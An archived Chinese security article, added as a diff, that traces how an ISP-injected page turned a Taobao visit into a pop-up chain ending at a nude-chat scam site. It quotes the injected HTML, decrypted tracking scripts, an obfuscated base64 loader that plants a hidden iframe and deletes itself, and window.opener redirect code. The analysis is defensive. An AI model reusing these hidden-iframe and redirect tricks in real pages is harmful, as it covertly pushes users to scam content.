@@ -1,0 +1,297 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>江苏电信流量劫持纪实：从淘宝跳转至裸聊网站</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>江苏电信流量劫持纪实：从淘宝跳转至裸聊网站</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2015-07-30 19:19:49
+
+<br>
+
+浏览：19438
+
+&nbsp;&nbsp;
+
+评论：46
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">江苏电信流量劫持纪实：从淘宝跳转至裸聊网站</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-07-30 19:19:49</span>
+<span class="meta_comments"><a href="articles-30851.html#comments">46</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">19438</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">笔者使用的是江苏电信，在网上找一个商品，于是从一个电商导购网站访问到淘宝爱分享（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fai.taobao.com%2F" target="_blank">http://ai.taobao.com/</a>）。接着令人瞠目的事情发生了，居然弹出一个裸聊网站（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.spxzz.com%2F" target="_blank">http://www.spxzz.com/</a>）。思考下有三种可能（本机肯定没有中马）：一是导购网站被挂马，二是ai.taobao.com被挂马，三是被广告商劫持（广告商故意或者广告商被挂马）。经过多次尝试，终于重现了，根据报文，于是我们来分析下，怎么一步步从淘宝访问到裸聊网站的。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1507/150730191879485337c0fee9d6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1507/150730191879485337c0fee9d6.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5"><strong>0x01 电信流量劫持</strong></font><br>
+如果目标网站没有被挂马，如果你机子没有中毒，当你访问a站却有奇怪的流量夹杂其中，那一定是运营商搞的鬼。<br>
+<br>
+运营商怎么做到的呢，原理也很简单，TCP三次握手的时候，运营商将伪造的包在真实的包之前提交给你，于是浏览器接受的是伪造的包，而真实的包被抛弃了。详细的技术细节大家可以参考：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsecurity.tencent.com%2Findex.php%2Fblog%2Fmsg%2F81" target="_blank">http://security.tencent.com/index.php/blog/msg/81</a><br>
+<br>
+本案中电信流量劫持返回的包如下：<div id="code0"><pre><code class="vb">&lt;!DOCTYPE HTML&gt;&lt;html&gt;&lt;head&gt;&lt;title&gt;&lt;/title&gt;&lt;script&gt;d=document;function u(){var f = d.location.href;d.getElementById("m").src=f+(f.indexOf("&amp;")&lt;0?'?':'&amp;')+'_t=t';}setTimeout(function(){d.getElementById("x").style.display='block';}, 2000);function c(){x.style.display="none"}&lt;/script&gt;&lt;style&gt;body {margin:0;color:#000;overflow:hidden;padding:0;height:100%;font-family:Arial}a{cursor:pointer;display:block;position:absolute;border:1px;border-radius:1em;background-color:#555;color:#eee;z-index:3;right:5px;top:5px;line-height:20px;text-align:center;width:20px;font-size:10px}#x{position:absolute;z-index:2;right:18px;bottom:0px;width:400px;height:300px}#i{display:block; position:absolute; z-index:1; width:100%; height:100%}&lt;/style&gt;&lt;/head&gt;&lt;body onLoad=u()&gt;&lt;div id=i&gt;&lt;iframe id=m frameborder=0 width=100% height=100%&gt;&lt;/iframe&gt;&lt;/div&gt;&lt;div id=x&gt;&lt;a onClick=c()&gt;X&lt;/a&gt;&lt;iframe src=http://ad.adtina.com/ad/206/2063 width=400 height=300 scrolling=no frameborder=0&gt;&lt;/iframe&gt;&lt;/div&gt;&lt;script&gt;var s=new Date().getTime();var n=Math.random();d.write("&lt;iframe frameborder=\"0\" src=\"http://221.231.148.199/1.htm?k=$1610763461$0$0$"+s+"$"+n+"$0\" width=\"0\" height=\"0\" scrolling=\"no\"&gt;&lt;/iframe&gt;");&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;</code></pre></div><font size="5"><strong>0x02 巧妙的js迷惑了用户，不动声色的弹出了广告</strong></font><br>
+<br>
+页面里第一个主iframe框架大小为100%，src也是原先（笔者访问）的网址，即<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fai.taobao.com%2F" target="_blank">http://ai.taobao.com/</a>。唯一与直接访问<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fai.taobao.com%2F" target="_blank">http://ai.taobao.com/</a>不同的是，右下角弹出了广告：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1507/1507301850ea9317d6e442d6cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1507/1507301850ea9317d6e442d6cf.png" class="size-full visible animated" width="398px"></a></div><br>
+<br>
+该广告是页面第二个iframe框架（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fad.adtina.com%2Fad%2F206%2F2063" target="_blank">http://ad.adtina.com/ad/206/2063</a>）输出的。该页面还有第三个iframe框架（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F221.231.148.199%2F1.htm" target="_blank">http://221.231.148.199/1.htm</a>），宽跟高设为0，没有显示，应该做统计用。<br>
+<br>
+<font size="5"><strong>0x03 广告页面分析</strong></font><br>
+<br>
+访问下<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fad.adtina.com%2Fad%2F206%2F2063" target="_blank">http://ad.adtina.com/ad/206/2063</a>，可以看到源码：<div id="code1"><pre><code class="vb">&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;/head&gt;<br>
+&lt;style type="text/css"&gt;<br>
+* {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; margin: 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; padding: 0;<br>
+}<br>
+.shadow {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; position:absolute; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; left:0; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; top:0; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; width:100%; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; height:100%; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; display:block; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; overflow:hidden; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; text-indent:-9999px;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; background:url(/static/image/block.png) 0 0 no-repeat;<br>
+}<br>
+&lt;/style&gt;<br>
+&lt;body&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='impuuid' name="impuuid" value="6d7f9595-e445-4364-97a5-9dc1cefb8be3" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='isCollect' name="isCollect"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; value="1" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='materialId' name="materialId"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; value="6297" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='adforcerReferer' name='adforcerReferer'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; value="" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='adId' name='adId' value="2063" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='userId' name='userId' value="" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='userIdType' name='userIdType'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; value="" /&gt;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='pv_collect_url' namd='pv_collect_url'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; value="http://stat.mdlkt.com:8900/statpv?" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" id='click_collect_url' namd='click_collect_url'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; value="http://stat.mdlkt.com:8900/statclick?" /&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;div id="picture"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; style="width:400px; height:300px;"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;div id="targetId"&gt;&lt;!-- 广告位：YJ-lv400-2 --&gt;&lt;script type="text/javascript" &gt;BAIDU_CLB_SLOT_ID = "1114773";&lt;/script&gt;&lt;script type="text/javascript" src="http://cbjs.baidu.com/js/o.js"&gt;&lt;/script&gt;&lt;/div&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;/div&gt;<br>
+&lt;/body&gt;<br>
+<br>
+&lt;/html&gt;<br>
+&lt;script src="http://static.1haofan.com/static/js/initstat_4sh.js?ver=10"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; type="text/javascript"&gt;&lt;/script&gt;</code></pre></div>关联的百度联盟cbjs.baidu.com不用管，调用的广告商自己的js是：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fstatic.1haofan.com%2Fstatic%2Fjs%2Finitstat_4sh.js%3Fver%3D10" target="_blank">http://static.1haofan.com/static/js/initstat_4sh.js?ver=10</a><br>
+<br>
+源码（加密过）解密如下：<div id="code2"><pre><code class="javascript">var iscollect=document.getElementById("isCollect").value;var adId=document.getElementById("adId").value;var impuuid=document.getElementById("impuuid").value;var userId=document.getElementById("userId").value;var jsParam=getJsParam();var ver=jsParam["ver"];var isneedesc=isExecStatCode();if(isneedesc!="-1"&amp;&amp;iscollect=="1"){document.write("&lt;div style='display: none;' id='statdiv' &gt;"+isneedesc+"&lt;\div&gt;");document.write(unescape("%3Cscript src='http://static.1haofan.com/static/js/stat_4sh.js?ver="+ver+" type='text/javascript'%3E%3C/script%3E"))};function getJsParam(){var sc=document.getElementsByTagName("script");var params=sc[sc.length-1].src.split("?")[1].split("&amp;");var args={};for(var i=0;i&lt;params.length;i++){var param=params[i].split("=");var key=param[0];var val=param[1];if(typeof args[key]=="undefined"){args[key]=val}else if(typeof args[key]=="string"){args[key]=[args[key]];args[key].push(val)}else{args[key].push(val)}};return args};function isExecStatCode(){var adforcerReferer=document.getElementById("adforcerReferer").value;var referer="";if(null==adforcerReferer||""==adforcerReferer){if(document){referer=document.referrer||''}}else{referer=adforcerReferer};var sxh="";var isneedesc="";if(window.ActiveXObject){sxh=new ActiveXObject("Microsoft.XMLHTTP")}else if(window.XMLHttpRequest){sxh=new XMLHttpRequest()};var ts=new Date().getTime();sxh.open("GET","/ad/pvneed?impuuid="+impuuid+"&amp;isHaveNHTStat=&amp;adId="+adId+"&amp;ts="+ts+"&amp;referer="+referer+"&amp;userId="+userId,false);sxh.onreadystatechange=function(){if(sxh.readyState==4&amp;&amp;sxh.status==200){isneedesc=sxh.responseText}};sxh.send("");return isneedesc}</code></pre></div>其中调用的stat_4sh.js源码解密如下：<div id="code3"><pre><code class="javascript">(function(){var f=document.getElementById("adId").value;var g=document.getElementById("materialId").value;var h=document.getElementById("pv_collect_url").value;var j=document.getElementById("click_collect_url").value;var k=document.getElementById("userId").value;var l=document.getElementById("adforcerReferer").value;var m=document.getElementById("impuuid").value;var n={resolution:200,iframes:[],interval:null,Iframe:function(){this.element=arguments[0];this.cb=arguments[1];this.hasTracked=false},track:function(a,b){this.iframes.push(new this.Iframe(a,b));if(!this.interval){var c=this;this.interval=setInterval(function(){c.checkClick()},this.resolution)}},checkClick:function(){if(document.activeElement){var a=document.activeElement;for(var i in this.iframes){if(a===this.iframes[i].element){if(this.iframes[i].hasTracked==false){this.iframes[i].cb.apply(window,[]);this.iframes[i].hasTracked=true}}else{this.iframes[i].hasTracked=false}}}}};if(document.getElementById("vframe")){n.track(document.getElementById("vframe"),function(e){var a=getArgs();var b=new Image(1,1);b.src=j+a+"&amp;pos=vframe"})}addEvent(document.getElementById("targetId"),"click",function(e){var a=getPosition(e);var b=a.x+","+a.y;var c=getArgs();var d=new Image(1,1);d.src=j+c+"&amp;pos="+b});function getPosition(a){a=a||window.event;var b={x:0,y:0};if(a.pageX||a.pageY){b.x=a.pageX;b.y=a.pageY}else{b.x=a.clientX+document.body.scrollLeft-document.body.clientLeft;b.y=a.clientY+document.documentElement.scrollTop}return b}function getArgs(){var a={};a.adId=f||'';a.materialId=g||'';a.userId=k||'';a.impuuid=m||'';if(null==l||""==l){if(document){a.referrer=document.referrer||''}}else{a.referrer=l}if(navigator){}var b=new Date().getTime();a.ts=b||'';var c='';for(var i in a){if(c!=''){c+='&amp;'}c+=i+'='+encodeURIComponent(a[i])}return c}var p=getArgs();var q=new Image(1,1);q.src=h+p;function addEvent(o,a,b){o.attachEvent?o.attachEvent('on'+a,b):o.addEventListener(a,b,false)}})();</code></pre></div>一方面调用了广告，一方面访问了<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fad.adtina.com%2Fad%2Fpvneed%3Fimpuuid%3D6d7f9595-e455-4364-97a6-9dc1cefb9be3%26amp%3BisHaveNHTStat%3D%26amp%3BadId%3D2063%26amp%3Bts%3D1438253101782%26amp%3Breferer%3D%26amp%3BuserId%3D" target="_blank">http://ad.adtina.com/ad/pvneed?impuuid=6d7f9595-e455-4364-97a6-9dc1cefb9be3&amp;isHaveNHTStat=&amp;adId=2063&amp;ts=1438253101782&amp;referer=&amp;userId=</a>。<br>
+<br>
+<font size="5"><strong>0x04 pvneed页面有问题</strong></font><br>
+<br>
+访问该pvneed页面，调用了两个js：<div id="code4"><pre><code class="vb">&lt;script src="http://s95.cnzz.com/z_stat.php?id=1255895286&amp;web_id=1255895286" language="JavaScript"&gt;&lt;/script&gt;<br>
+&lt;script src="http://404.1haofan.com/pp/o.js" &gt;&lt;/script&gt;</code></pre></div>一个是站长统计咱们不管，还有个很奇怪：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F404.1haofan.com%2Fpp%2Fo.js" target="_blank">http://404.1haofan.com/pp/o.js</a>，是主广告的另外一个子域名。<br>
+<br>
+源码经过加密，解密后发现是混淆的：<div id="code5"><pre><code class="javascript">var c36d3f81=new Array(-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,-1,62,-1,-1,-1,63,52,53,54,55,56,57,58,59,60,61,-1,-1,-1,-1,-1,-1,-1,0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,-1,-1,-1,-1,-1,-1,26,27,28,29,30,31,32,33,34,35,36,37,38,39,40,41,42,43,44,45,46,47,48,49,50,51,-1,-1,-1,-1,-1);function bd7d9aa0(O1847d52){var O31e9abc,cf48cc17,eadc81fb,O4489413;var b74374ef,bfa14f5e,O8f2f6e7;bfa14f5e=O1847d52.length;b74374ef=0;O8f2f6e7="";while(b74374ef&lt;bfa14f5e){do{O31e9abc=c36d3f81[O1847d52.charCodeAt(b74374ef++)&amp;0xff]}while(b74374ef&lt;bfa14f5e&amp;&amp;O31e9abc==-1);if(O31e9abc==-1)break;do{cf48cc17=c36d3f81[O1847d52.charCodeAt(b74374ef++)&amp;0xff]}while(b74374ef&lt;bfa14f5e&amp;&amp;cf48cc17==-1);if(cf48cc17==-1)break;O8f2f6e7+=String.fromCharCode((O31e9abc&lt;&lt;2)|((cf48cc17&amp;0x30)&gt;&gt;4));do{eadc81fb=O1847d52.charCodeAt(b74374ef++)&amp;0xff;if(eadc81fb==61)return O8f2f6e7;eadc81fb=c36d3f81[eadc81fb]}while(b74374ef&lt;bfa14f5e&amp;&amp;eadc81fb==-1);if(eadc81fb==-1)break;O8f2f6e7+=String.fromCharCode(((cf48cc17&amp;0XF)&lt;&lt;4)|((eadc81fb&amp;0x3C)&gt;&gt;2));do{O4489413=O1847d52.charCodeAt(b74374ef++)&amp;0xff;if(O4489413==61)return O8f2f6e7;O4489413=c36d3f81[O4489413]}while(b74374ef&lt;bfa14f5e&amp;&amp;O4489413==-1);if(O4489413==-1)break;O8f2f6e7+=String.fromCharCode(((eadc81fb&amp;0x03)&lt;&lt;6)|O4489413)};return O8f2f6e7};function dc24dce2(O1847d52){var O8f2f6e7,b74374ef,bfa14f5e,O4c68444;var O73325c3,df8369fd;O8f2f6e7="";bfa14f5e=O1847d52.length;b74374ef=0;while(b74374ef&lt;bfa14f5e){O4c68444=O1847d52.charCodeAt(b74374ef++);switch(O4c68444&gt;&gt;4){case 0:case 1:case 2:case 3:case 4:case 5:case 6:case 7:O8f2f6e7+=O1847d52.charAt(b74374ef-1);break;case 12:case 13:O73325c3=O1847d52.charCodeAt(b74374ef++);O8f2f6e7+=String.fromCharCode(((O4c68444&amp;0x1F)&lt;&lt;6)|(O73325c3&amp;0x3F));break;case 14:O73325c3=O1847d52.charCodeAt(b74374ef++);df8369fd=O1847d52.charCodeAt(b74374ef++);O8f2f6e7+=String.fromCharCode(((O4c68444&amp;0x0F)&lt;&lt;12)|((O73325c3&amp;0x3F)&lt;&lt;6)|((df8369fd&amp;0x3F)&lt;&lt;0));break}};return O8f2f6e7};function f4ba20e2(){var O8d28e15=document.getElementsByTagName("script");var O8966122=O8d28e15[O8d28e15.length-1];O8966122.parentNode.removeChild(O8966122)};f4ba20e2();function O7233af5(ab163012){var b74374ef=document.createElement("iframe");b74374ef.src=ab163012;b74374ef.scrolling="auto";b74374ef.frameborder="0";b74374ef.width="0px";b74374ef.height="0px";b74374ef.border="0";b74374ef.marginwidth="0";b74374ef.marginheight="0";return b74374ef};function cb4e1391(){var de3c27ad=document.referrer;if(de3c27ad=="")return;var O3983e42=dc24dce2(bd7d9aa0("aHR0cDovL3d3dy5qaWFua2FuZ3dhbmcueHl6L2ZlaXhpYW5nLnBocA=="));var O7426c7e=dc24dce2(bd7d9aa0("aHR0cDovL3d3dy55bXk1MjAuY29tL3BhaW1pbmcv"));var O1549c7d=document.createElement("div");O1549c7d.appendChild(O7233af5(O3983e42));O1549c7d.id="sdv";document.body.appendChild(O1549c7d);var O1549c7d=document.getElementById("sdv");setTimeout("sdv.parentNode.removeChild(sdv)",6000)};setTimeout(cb4e1391,3000);</code></pre></div>但是其中的base64加密还是可以看出来的，aHR0cDovL3d3dy5qaWFua2FuZ3dhbmcueHl6L2ZlaXhpYW5nLnBocA==，解密出来后是：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.jiankangwang.xyz%2Ffeixiang.php" target="_blank">http://www.jiankangwang.xyz/feixiang.php</a><br>
+<br>
+<font size="5"><strong>0x05 jiankangwang.xyz推送裸聊站</strong></font><br>
+<br>
+jiankangwang.xyz的php（直接访问只输出站长统计）在广告调用的时候转向了：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffhfg.vipsinaapp.com%2Fa.php" target="_blank">http://fhfg.vipsinaapp.com/a.php</a>，使用的是新浪云的vip，得到的js代码为：<div id="code6"><pre><code class="javascript">&lt;script&gt;window.opener.location="http://fhfg.vipsinaapp.com/geili.php"&lt;/script&gt;&lt;script&gt;<br>
+window.history.go(-1);<br>
+&lt;/script&gt;<br>
+&lt;script&gt;<br>
+setTimeout('window.top.location="http://www.reedaa.com"',500);<br>
+&lt;/script&gt;</code></pre></div>选项卡直接转向<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffhfg.vipsinaapp.com%2Fgeili.php" target="_blank">http://fhfg.vipsinaapp.com/geili.php</a>，geili.php转向了<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffhfg.vipsinaapp.com%2Fgeilia.php" target="_blank">http://fhfg.vipsinaapp.com/geilia.php</a>。geilia.php显示的代码如下：<div id="code7"><pre><code class="vb">&lt;script&gt;window.opener.location="baidu.php?w2"&lt;/script&gt;&lt;div style="display:none"&gt;&lt;script src="http://s6.cnzz.com/z_stat.php?id=1255723072&amp;web_id=1255723072" language="JavaScript"&gt;&lt;/script&gt;&lt;/div&gt;<br>
+&lt;!DOCTYPE html&gt;<br>
+&lt;html lang="en" xmlns="http://www.w3.org/1999/xhtml"&gt;<br>
+&lt;head&gt;<br>
+&nbsp;&nbsp;&lt;meta charset="gb2312" /&gt;<br>
+&nbsp;&nbsp;&lt;title&gt;裸聊+100%同城上门服务&lt;/title&gt;<br>
+&nbsp; &nbsp; &lt;script type="text/javascript" src="http://n.sinaimg.cn/news/content2014/jquery-1.11.1.min.js"&gt;&lt;/script&gt;<br>
+&lt;script type="text/javascript" src="//t.cn/RLwivv8?sinaimg.cn"&gt;&lt;/script&gt;<br>
+&lt;script src="http://int.dpool.sina.com.cn/iplookup/iplookup.php?format=js" type="text/javascript" charset="gb2312"&gt;&lt;/script&gt;<br>
+&lt;/head&gt;<br>
+&lt;body style="background-color: #FFCCFF" onbeforeunload=return("亲，本地区有大量MM在线，看看内页再走也不迟！有惊喜哦")&gt;<br>
+&nbsp;&nbsp;&lt;div class="Box"&gt;<br>
+&nbsp; &nbsp; &lt;div class="outBox"&gt;&lt;/div&gt;<br>
+&nbsp; &nbsp; &lt;div class="inBox"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;div class="block1"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;h1&gt;同城裸聊+上门服务&lt;/h1&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p class="text1"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 现在&lt;script type="text/javascript"&gt;&nbsp; &nbsp;<br>
+//&lt;![CDATA[&nbsp; &nbsp;<br>
+&nbsp; &nbsp;//alert(IPData.join('\n'));&nbsp; &nbsp;<br>
+&nbsp; &nbsp;if(remote_ip_info.province==remote_ip_info.city){<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; document.write(remote_ip_info.province);<br>
+&nbsp; &nbsp;}else{<br>
+&nbsp; &nbsp;document.write(remote_ip_info.province);<br>
+&nbsp; &nbsp;document.write(remote_ip_info.city);<br>
+&nbsp; &nbsp;}<br>
+//]]&gt;&nbsp; &nbsp;<br>
+&lt;/script&gt;本地有超过2500名以上美女在线<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&lt;br /&gt;我们需要验证你是否满足加入条件<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/p&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p class="text"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 你很幸运, 我们为有限制注册，今天男士开放少量注册. <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;br /&gt;请确认以下问题&lt;br /&gt;祝您愉快！<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/p&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;span class="line"&gt;&lt;span&gt;&lt;/span&gt;&lt;/span&gt;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;div class="block2"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;span class="q"&gt;1. 您超过18岁了吗?&lt;/span&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;div class="buttons"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;a class="btn yes" href="#"&gt;是的&lt;/a&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;span&gt;or&lt;/span&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;a class="btn no" href="#"&gt;没有&lt;/a&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;div class="block3"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;span class="q"&gt;2. 假如您遇到你认识的美女，你是否选择保护她们的隐私?&lt;/span&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;div class="buttons"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;a class="btn yes" href="#"&gt;会的&lt;/a&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;span&gt;or&lt;/span&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;a class="btn no" href="#"&gt;不会&lt;/a&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;div class="block4"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt;请稍等...&lt;br /&gt;正在检查您的注册资格...&lt;/p&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;div class="progressBar"&gt;&lt;div class="progress"&gt;&lt;/div&gt;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;div class="block5"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;h1&gt;好极了！&lt;/h1&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p class="text"&gt;您现在可以进行注册&lt;/p&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p class="text1"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 点击加入&lt;br /&gt;系统将自动匹配部分美女供您选择！<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/p&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;span class="line"&gt;&lt;span&gt;&lt;/span&gt;&lt;/span&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;script type="text/javascript"&gt; <br>
+(function(){<br>
+var qs = location['search'].replace(/^\?/, '').split('&amp;'), $_GET = {}, i;<br>
+for (i in qs) {<br>
+qs[i] = qs[i].split('=');<br>
+$_GET[qs[i][0]] = qs[i][1];<br>
+}<br>
+document.write('&lt;div class="buttons"&gt; &lt;a class="btn yes" href="http://tzwb.ccsw012.com/Go.do?ProID=736" target="_blank"&gt;加入&lt;/a&gt;&lt;/div&gt;');<br>
+})();<br>
+&lt;/script&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp; &lt;/div&gt;<br>
+&nbsp;&nbsp;&lt;/div&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ftzwb.ccsw012.com%2FGo.do%3FProID%3D736" target="_blank">http://tzwb.ccsw012.com/Go.do?ProID=736</a>转向了裸聊站：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.spxzz.com%2FReg%2F3%2Findex.htm%3F736" target="_blank">http://www.spxzz.com/Reg/3/index.htm?736</a><br>
